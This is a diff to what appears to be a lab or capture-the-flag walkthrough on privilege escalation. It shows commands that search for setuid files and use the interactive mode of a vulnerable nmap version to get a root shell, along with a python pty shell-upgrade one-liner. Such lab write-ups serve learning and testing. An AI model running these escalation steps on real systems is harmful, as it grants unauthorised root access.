@@ -19,9 +19,9 @@ Now you will login as user who has started http process on target machine in our
 H) look out for setuid files using find command - find / -perm -u=s -type f 2>/dev/null
 <img width="758" height="437" alt="image" src="https://github.com/user-attachments/assets/397cec5a-2650-4508-86c2-020cd73e5344" />
 I) Start a new terminal 
-    Type 
-     nmap --interactive ( nmap version here is 3.18) vulnerable version !
-     !whoami
-     !sh
-     python -c 'import pty; pty.spawn("/bin/bash")' # This will convert your half shell to full shell
+    Type below commands on the prompt
+
+    * nmap --interactive ( nmap version here is 3.18) vulnerable version !
+    * !whoami
+    * python -c 'import pty; pty.spawn("/bin/bash")' # This will convert your half shell to full shell
 I) you are logged in as root now ! hurray
